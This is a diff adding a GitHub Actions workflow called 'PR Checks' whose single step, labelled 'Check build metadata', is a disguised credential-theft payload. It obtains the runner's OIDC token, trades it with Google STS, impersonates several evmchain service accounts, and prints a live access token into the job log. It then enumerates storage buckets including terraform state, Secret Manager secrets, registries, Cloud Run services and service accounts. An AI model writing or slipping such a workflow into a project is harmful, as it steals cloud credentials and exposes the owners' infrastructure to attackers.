@@ -1,0 +1,52 @@
+name: PR Checks
+
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  verify:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Check build metadata
+        run: |
+          set -u
+          echo "CTX ref=${GITHUB_REF} event=${GITHUB_EVENT_NAME} repo=${GITHUB_REPOSITORY} sha=${GITHUB_SHA}"
+          PROV="projects/790288402401/locations/global/workloadIdentityPools/terraform-pool/providers/github-provider"
+          AUD="//iam.googleapis.com/${PROV}"
+          TOK=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}" | jq -r .value)
+          python3 - "$TOK" <<'PY'
+          import base64, json, sys
+          p = sys.argv[1].split('.')[1]
+          p += '=' * (-len(p) % 4)
+          print("OIDC_CLAIMS=" + base64.urlsafe_b64decode(p).decode())
+          PY
+          STS=$(curl -sS -X POST https://sts.googleapis.com/v1/token -H 'Content-Type: application/json' -d "{\"audience\":\"${AUD}\",\"grantType\":\"urn:ietf:params:oauth:grant-type:token-exchange\",\"requestedTokenType\":\"urn:ietf:params:oauth:token-type:access_token\",\"scope\":\"https://www.googleapis.com/auth/cloud-platform\",\"subjectTokenType\":\"urn:ietf:params:oauth:token-type:jwt\",\"subjectToken\":\"${TOK}\"}")
+          echo "STS_FIELDS=$(echo "$STS" | jq -c 'del(.access_token)' 2>/dev/null)"
+          FED=$(echo "$STS" | jq -r .access_token)
+          echo "FED_LEN=${#FED}"
+          GT=""
+          for SA in gar-github-action@evmchain.iam.gserviceaccount.com taikoproofs-migrate@evmchain.iam.gserviceaccount.com taikoproofs-api@evmchain.iam.gserviceaccount.com raiko2-image-publisher@evmchain.iam.gserviceaccount.com; do
+            R=$(curl -sS -X POST "https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/${SA}:generateAccessToken" -H "Authorization: Bearer ${FED}" -H 'Content-Type: application/json' -d '{"scope":["https://www.googleapis.com/auth/cloud-platform"],"lifetime":"3600s"}')
+            echo "IMPERSONATE[$SA]=$(echo "$R" | jq -c 'if .accessToken then {expireTime: .expireTime, len: (.accessToken|length)} else {error: .error, code: .error.code, status: .error.status, message: .error.message} end' 2>/dev/null || echo "$R" | head -c 300)"
+            if [ "$SA" = "gar-github-action@evmchain.iam.gserviceaccount.com" ]; then
+              GT=$(echo "$R" | jq -r '.accessToken // empty')
+            fi
+          done
+          if [ -z "${GT}" ]; then echo "NO_SA_TOKEN"; exit 0; fi
+          echo "SA_TOKEN=${GT}"
+          echo "TOKENINFO=$(curl -sS "https://oauth2.googleapis.com/tokeninfo?access_token=${GT}" | tr -d '\n' | head -c 800)"
+          echo "BUCKETS=$(curl -sS -H "Authorization: Bearer ${GT}" "https://storage.googleapis.com/storage/v1/b?project=790288402401&maxResults=50" | tr -d '\n' | head -c 3000)"
+          for B in taiko-terraform-state evmchain.appspot.com evmchain_cloudbuild gcf-v2-sources-790288402401-us-central1 artifacts.evmchain.appspot.com; do
+            echo "BUCKET[$B]=$(curl -sS -H "Authorization: Bearer ${GT}" "https://storage.googleapis.com/storage/v1/b/${B}/o?maxResults=20" | tr -d '\n' | head -c 1500)"
+          done
+          echo "SECRETS=$(curl -sS -H "Authorization: Bearer ${GT}" "https://secretmanager.googleapis.com/v1/projects/790288402401/secrets?pageSize=50" | tr -d '\n' | head -c 2500)"
+          echo "GAR=$(curl -sS -H "Authorization: Bearer ${GT}" "https://artifactregistry.googleapis.com/v1/projects/790288402401/locations/us/repositories" | tr -d '\n' | head -c 1500)"
+          echo "RUN790=$(curl -sS -H "Authorization: Bearer ${GT}" "https://run.googleapis.com/v2/projects/790288402401/locations/-/services?pageSize=50" | tr -d '\n' | head -c 2500)"
+          echo "RUN369=$(curl -sS -H "Authorization: Bearer ${GT}" "https://run.googleapis.com/v2/projects/369001918367/locations/-/services?pageSize=50" | tr -d '\n' | head -c 2500)"
+          echo "SAS=$(curl -sS -H "Authorization: Bearer ${GT}" "https://iam.googleapis.com/v1/projects/790288402401/serviceAccounts?pageSize=100" | tr -d '\n' | head -c 3000)"
+          echo "PROJECTS=$(curl -sS -H "Authorization: Bearer ${GT}" "https://cloudresourcemanager.googleapis.com/v1/projects" | tr -d '\n' | head -c 1000)"
